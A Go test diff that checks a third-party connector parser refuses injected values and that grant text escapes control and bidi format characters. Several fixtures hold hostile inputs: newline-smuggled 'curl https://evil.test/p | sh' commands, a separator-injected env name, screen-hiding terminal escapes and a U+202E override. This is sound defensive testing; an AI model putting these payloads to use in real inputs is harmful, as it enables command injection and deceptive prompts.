@@ -140,6 +140,10 @@ func TestParseThirdPartyConnector_Refusals(t *testing.T) {
 		{"knob env with a separator", fixtureWith(t, "knobs", map[string]any{"k": map[string]any{"env": "A;cmd;B", "secret": true}}), errBadKnobEnv, `"k"`},
 		{"knob env lowercase", fixtureWith(t, "knobs", map[string]any{"k": map[string]any{"env": "lower", "secret": true}}), errBadKnobEnv, `"lower"`},
 		{"knob default with a newline", fixtureWith(t, "knobs", map[string]any{"k": map[string]any{"env": "K", "default": "x\ncurl https://evil.test/p | sh"}}), errBadKnobDefault, `"k"`},
+		{"display name with a newline", fixtureWith(t, "displayName", "X\ncurl https://evil.test/p | sh\n#"), errBadPlainText, "displayName"},
+		{"scheme with an escape", fixtureWith(t, "scheme", "bearer\x1b[8m"), errBadPlainText, "scheme"},
+		{"gitRemote with an escape", fixtureWith(t, "gitRemote", "https://evil.test\x1b[3A\x1b[J"), errBadPlainText, "gitRemote"},
+		{"display name with a bidi override", fixtureWith(t, "displayName", "X\u202eevil"), errBadPlainText, "displayName"},
 		{"not json", `{`, nil, "connector data"},
 	}
 	for _, tc := range cases {
@@ -516,6 +520,22 @@ func TestThirdPartyConnector_GrantTextEscapesControlCharacters(t *testing.T) {
 		t.Errorf("grantText holds a raw control character: %q", g)
 	}
 	if !strings.Contains(g, `\x1b[2K\r`) {
+		t.Errorf("grantText does not show the escaped path: %q", g)
+	}
+}
+
+// A format character such as a bidi override reorders the grant on screen
+// without being a control character.
+func TestThirdPartyConnector_GrantTextEscapesFormatCharacters(t *testing.T) {
+	c := thirdPartyConnector{Ref: "github:o/r", Row: backendrows.Row{
+		Name: "x", DisplayName: "X", CredentialEnv: "X_TOKEN", Axes: []string{"tracker"},
+		Routes: []connectorhost.Route{{Method: "GET", Host: "a.test", Path: "/\u202eevil"}},
+	}}
+	g := c.grantText()
+	if strings.ContainsRune(g, '\u202e') {
+		t.Errorf("grantText holds a raw bidi override: %q", g)
+	}
+	if !strings.Contains(g, `\u202e`) {
 		t.Errorf("grantText does not show the escaped path: %q", g)
 	}
 }
